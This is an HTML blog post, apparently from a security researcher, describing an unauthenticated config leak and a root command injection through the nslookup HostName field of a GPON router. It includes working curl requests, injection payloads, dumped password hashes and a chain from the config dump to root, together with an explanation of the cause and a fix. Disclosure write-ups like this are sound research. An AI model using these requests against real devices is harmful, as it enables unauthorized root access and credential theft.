@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Root RCE on a GPON Router Through nslookup HostName | xenon</title>
+  <meta name="description" content="Red Teamer, Web application security researcher.">
+  <meta name="theme-color" content="#1e1e2e">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Root RCE on a GPON Router Through nslookup HostName | xenon">
+  <meta property="og:description" content="Red Teamer, Web application security researcher.">
+  <meta property="og:image" content="https://x3n0n.lol/assets/img/mark.jpg">
+  <meta name="twitter:card" content="summary">
+  <link rel="icon" type="image/jpeg" href="../assets/img/mark.jpg">
+  <link rel="preload" href="../assets/fonts/Inter-Regular.ttf" as="font" type="font/ttf" crossorigin>
+  <link rel="stylesheet" href="../assets/css/tokens.css">
+  <link rel="stylesheet" href="../assets/css/site.css">
+  <script src="../assets/js/site.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+
+  <header class="site-header">
+    <div class="wrap header-inner">
+      <a class="brand" href="/">
+        <img src="../assets/img/mark.jpg" alt="" width="24" height="24">
+        <span>
+          <span class="brand-name">xenon</span>
+          <span class="brand-sub">Security Researcher</span>
+        </span>
+      </a>
+      <nav class="nav" aria-label="Primary">
+        <ul class="nav-links">
+          <li><a href="/" data-nav="top">Home</a></li>
+          <li><a href="/#projects" data-nav="projects">Projects</a></li>
+          <li><a href="/blog" data-nav="blog" class="active" aria-current="page">Blogs</a></li>
+          <li><a href="/contact" data-nav="contact">Contact</a></li>
+        </ul>
+        <button class="search-btn" type="button" data-palette-open aria-label="Open command palette">search <kbd>⌘K</kbd></button>
+        <button class="menu-btn" type="button" data-menu-toggle aria-expanded="false" aria-controls="mobile-drawer" aria-label="Toggle navigation menu">☰</button>
+      </nav>
+    </div>
+  </header>
+
+  <div class="drawer" id="mobile-drawer" hidden>
+    <ul>
+      <li><a href="/">Home</a></li>
+      <li><a href="/#projects">Projects</a></li>
+      <li><a href="/blog" class="active">Blogs</a></li>
+      <li><a href="/contact">Contact</a></li>
+      <li><button class="btn" type="button" data-palette-open>Search</button></li>
+    </ul>
+  </div>
+
+  <main id="main">
+    <article class="wrap article">
+      <header class="article-head">
+        <h1>Root RCE on a GPON Router Through nslookup HostName</h1>
+        <p class="article-meta">Web | December 30, 2026</p>
+      </header>
+
+      <div class="post-content">
+        <p>The target was a GPON ONT at <code>http://192.168.1.1</code> running <code>ty_httpd</code> on Linux 4.1.52 armv7l. The login page identifies it as product TG2212, vendor SCTY. I had the web admin account, so my goal was to get from the web UI to a shell on the device.</p>
+
+        <h2>How the web UI works</h2>
+        <p>Login is handled by <code>POST /login.cgi</code>. The form takes two fields:</p>
+        <ul>
+          <li><code>username</code>: the web account name.</li>
+          <li><code>password</code>: the account password, base64 encoded before it is sent.</li>
+        </ul>
+        <p>The config and login page expose three account entries:</p>
+        <ul>
+          <li><code>admin</code>: web administrator account. The login page leaks <code>TeleComAccount='admin'</code> and the password sits in <code>X_CUSTOM_TeleComAccount/Password</code>.</li>
+          <li><code>telecomadmin</code>: telecom administrator account. It belongs to the <code>X_CUSTOM_TeleComAccount</code> block and is the provider-side admin account.</li>
+          <li><code>user</code>: normal web user account. The login page leaks <code>UserUserName='user'</code>, its password is in <code>X_BROADCOM_COM_LoginCfg/UserPassword</code>, and the same name is set as <code>FtpUserName</code>.</li>
+        </ul>
+        <p>The server does not set a session cookie. The session is stored server side and keyed to the client IP, so every request from a script has to come from the same source address. I am not including the raw login request here since it contains sensitive credentials.</p>
+        <p>Behind the UI, the AJAX handlers follow the same pattern. A request goes to <code>POST /uajax/&lt;page&gt;_json.htm</code> with <code>Content-Type: json</code>. The body is a serialized form:</p>
+        <pre class="term"><code>a=set&amp;x=&lt;fullPath&gt;&amp;&lt;Field&gt;=&lt;value&gt;...</code></pre>
+        <p>Some responses come back as HTTP/0.9, so curl needs <code>--http0.9</code> to handle them cleanly.</p>
+
+        <h2>Looking at the diagnostics pages</h2>
+        <p>The router has several diagnostic tools under <code>/uajax</code>: ping, ping6, traceroute, traceroute6 and nslookup. I started with ping because it is the usual place for command injection in router firmware. The handler accepted the Host value, but every separator I tried came back with <code>Error_CannotResolveHostName</code>. The same happened on traceroute. That error shows up before any command runs, so the handler looks like it resolves the hostname first and rejects anything that does not resolve.</p>
+        <p>nslookup is a separate handler. It uses the <code>InternetGatewayDevice.NSLookupDiagnostics.</code> path and the field name <code>HostName</code>. The initial request with a normal address looked like this:</p>
+        <pre class="term"><code>a=set&amp;x=InternetGatewayDevice.NSLookupDiagnostics.&amp;HostName=1.1.1.1&amp;DiagnosticsState=Requested</code></pre>
+        <p>That produced normal nslookup output. The interesting part is what happens when the host value includes a shell separator.</p>
+
+        <figure class="img-block">
+          <img src="../assets/images/router_nslookup.png" alt="nslookup Diagnostics page on 192.168.1.1" loading="lazy">
+        </figure>
+
+        <h2>Command injection</h2>
+        <p>The <code>HostName</code> value is embedded directly into the command line used for nslookup, without quotes, and then handed to a shell. A value like <code>1.1.1.1;cat /etc/passwd</code> becomes:</p>
+        <pre class="term"><code>nslookup 1.1.1.1;cat /etc/passwd</code></pre>
+        <p>Everything after the semicolon runs as a separate command. The handler redirects the output to <code>/tmp/nslookup.tmp</code> and returns that file in the <code>NslookupResult</code> JSON field.</p>
+        <p>Semicolons, pipes, backticks and <code>$(cmd)</code> all worked. The first payload I used was <code>cat /etc/passwd</code> because the output is easy to recognize and it does not depend on a busybox applet being present.</p>
+
+        <figure class="img-block">
+          <img src="../assets/images/router_burp.png" alt="Burp Repeater request injecting HostName and response showing the /etc/passwd output" loading="lazy">
+        </figure>
+        <h2>The one-request lag</h2>
+        <p>The handler has a small quirk. The response to the request that triggers the command does not contain the new output. The next request to the same endpoint returns the previous command's output in <code>NslookupResult</code>. The flow is: send the payload, then send a read request and parse the result.</p>
+        <p>Here is the working sequence from the PoC:</p>
+        <pre class="term"><code>B64=$(printf '&lt;admin-password&gt;' | base64)
+curl -s --http0.9 -X POST http://192.168.1.1/login.cgi \
+  --data-urlencode username=admin --data-urlencode "password=$B64"
+
+curl -s --http0.9 -X POST http://192.168.1.1/uajax/diagnostics_nslookup_json.htm \
+  -H 'Content-Type: json' \
+  --data-raw 'a=set&amp;x=InternetGatewayDevice.NSLookupDiagnostics.&amp;HostName=1.1.1.1%3bcat%20/etc/passwd&amp;DiagnosticsState=Requested'
+
+curl -s --http0.9 -X POST http://192.168.1.1/uajax/diagnostics_nslookup_json.htm</code></pre>
+        <p>The read request returns something like this:</p>
+        <pre class="term"><code>"NslookupResult":'admin:$1$Ul.6UR/g$poLBnBFTYQjWx8lqkTBAo.:0:0:Administrator:/:/bin/sh
+support:$1$CZDhdEWp$A86lcdur5I3rSqWi.MW861:0:0:Technical Support:/:/bin/sh
+user:$1$7Dkic6UY$V4nUDnagDxuZ2wFFJ/yIN/:0:0:Normal User:/:/bin/sh
+nobody:$1$x2Q618O7$pBkeuKXLxBUH2aNNBrSax0:0:0:nobody for ftp:/:/bin/sh',</code></pre>
+        <p>Every login shell in that file uses UID 0 and GID 0. Commands from the web handler run as root, so there is no need to escalate further.</p>
+
+         <figure class="img-block">
+          <img src="../assets/images/router_passwd.png" alt="Terminal output of cat /etc/passwd returned through the nslookup injection" loading="lazy">
+        </figure>
+
+        <h2>Checking the system</h2>
+        <p>To confirm the OS version I sent the same handler with <code>uname -a</code> and <code>cat /proc/version</code>:</p>
+        <pre class="term"><code>HostName=1.1.1.1;uname -a;cat /proc/version</code></pre>
+        <p>The output showed <code>Linux (none) 4.1.52 #1 SMP PREEMPT ... armv7l</code> and the build string with GCC 5.5.0 from the SCTY buildroot. The device runs busybox 1.30.1. Some common busybox applets were missing on this build, including <code>printf</code>, <code>head</code>, <code>id</code> and <code>base64</code>. That matters for longer payloads: use <code>echo</code> for file writes and check which applets exist before building a chain. Some commands such as <code>id</code> and <code>ps</code> also came back empty because of output buffering and escaping in the result handler. <code>cat /etc/passwd</code> and <code>uname -a</code> were the reliable proofs.</p>
+
+        <h2>How to confirm the command ran as root</h2>
+        <p>The obvious check would be <code>id</code>, but that is exactly where this firmware gets annoying. The busybox build on the router does not include the <code>id</code> applet, along with <code>printf</code>, <code>head</code> and <code>base64</code>. Running <code>id</code> through the injection handler just returned an empty result, and <code>ps</code> did the same because of output buffering and escaping in the result handler. An empty response from <code>id</code> does not prove the command did not run, it only proves the command could not produce output in that handler. So <code>id</code> was not usable as proof and I had to use a path that exists on the system and prints readable text.</p>
+        <p>For in-band confirmation, send a payload that prints a marker and read the next request's <code>NslookupResult</code>:</p>
+        <pre class="term"><code>HostName=1.1.1.1;echo RCE_OK;cat /proc/self/status</code></pre>
+        <p>In the output, check the <code>Uid:</code> and <code>Gid:</code> lines. All four values on each line should be <code>0</code> if the command is running as root. The <code>echo RCE_OK</code> marker confirms the command ran, and <code>/proc/self/status</code> shows the real UID, effective UID, saved UID and filesystem UID of the shell process that ran it. <code>cat</code> exists on the device and <code>/proc</code> is mounted, so reading <code>/proc/self/status</code> gives the UID of the actual process spawned by the nslookup handler instead of relying on a missing applet. The <code>/etc/passwd</code> output from earlier also showed every login account with UID 0 and GID 0, so the accounts on the device are root accounts as well.</p>
+
+        <figure class="img-block">
+          <img src="../assets/images/router_uid.png" alt="Terminal output of cat /proc/self/status showing Uid and Gid values set to 0" loading="lazy">
+        </figure>
+
+        <p>For blind confirmation, I sent the ICMP test with <code>ping</code> and watched the traffic on my machine at <code>192.168.1.4</code>. If the router sends echo requests back to my address, the injected command ran even when the result field is empty. In the original run, I also checked the reverse shell session with <code>echo STILL_ALIVE</code>; the shell returned the same string, which confirmed the session was still alive after the HTTP request finished.</p>
+
+            <figure class="img-block">
+          <img src="../assets/images/router_firm_version.png" alt="Terminal output of uname -a and cat /proc/version from the router" loading="lazy">
+        </figure>
+
+        <h2>Blind confirmation over ICMP</h2>
+        <p>In-band output is convenient, but the same injection works without reading anything back. Sending <code>1.1.1.1;ping -c 3 192.168.1.4</code> made the router send three ICMP echo requests to my machine at <code>192.168.1.4</code>. I tested four payloads and captured twelve echo requests in four groups of three in <code>rce_oob_icmp.pcap</code>. That is useful when the result field is empty or when a command does not produce text output.</p>
+
+        <figure class="img-block">
+          <img src="../assets/images/router_icmp_oob.png" alt="Terminal output of the injected ping command and a tcpdump capture of ICMP echo requests" loading="lazy">
+        </figure>
+
+        <h2>Why ping was filtered and nslookup was not</h2>
+        <p>The difference between the handlers is the check that runs before execution. Ping and traceroute call <code>getaddrinfo()</code> first. If the input contains shell metacharacters, resolution fails and the handler returns <code>Error_CannotResolveHostName</code>. The nslookup handler does not have that check. It passes <code>HostName</code> to the nslookup command through the shell, and the shell treats the separators as command boundaries.</p>
+        <p>For the fix, the host value should never reach a shell. Resolve the hostname with <code>getaddrinfo()</code> and execute nslookup with a fixed argv, for example <code>execv("/bin/busybox", {"nslookup", host, NULL})</code>. Input validation on the host field is still a good idea, but the main fix is removing the shell from the path.</p>
+
+        <h2>The config leak that feeds the login</h2>
+        <p>The web login was not the only way in. Any request whose path ends in lowercase <code>.xml</code> is routed to the config export handler without authentication. <code>GET /sitemap.xml</code>, or any other lowercase <code>.xml</code> path, returns the full 84 KB <code>DslCpeConfig</code> with the admin and user passwords, FTP credentials, PPPoE credentials and WiFi PSK inside. Uppercase <code>.XML</code> returns 405, and paths like <code>foo.xml.bak</code> return 404.</p>
+        <p>Because the leaked config includes the admin password, the chain from an unauthenticated request to the config dump, then to <code>login.cgi</code>, then to the nslookup injection is enough to get root without guessing a password. The PoC is in <code>pocs/poc_unauth_config.sh</code>.</p>
+        <p>Both issues come down to input handling on a small embedded web server. The <code>.xml</code> route trusts the file extension for access control, and the nslookup handler trusts the diagnostic field enough to pass it into a shell. The same code patterns show up in routers that are still in service.</p>
+      </div>
+
+      <p class="article-back"><a class="btn" href="/blog">← Return to Archive</a></p>
+    </article>
+  </main>
+
+  <footer class="site-footer">
+    <div class="wrap footer-inner">
+      <span>xen-i0 · security research</span>
+      <span>2026</span>
+    </div>
+  </footer>
+
+  <div class="palette-backdrop" id="palette-backdrop" hidden>
+    <div class="palette" id="palette" role="dialog" aria-modal="true" aria-label="Command palette">
+      <input class="palette-input" id="palette-input" type="text" placeholder="Jump to..." autocomplete="off" spellcheck="false" aria-label="Jump to">
+      <div class="palette-results" id="palette-results"></div>
+    </div>
+  </div>
+</body>
+</html>
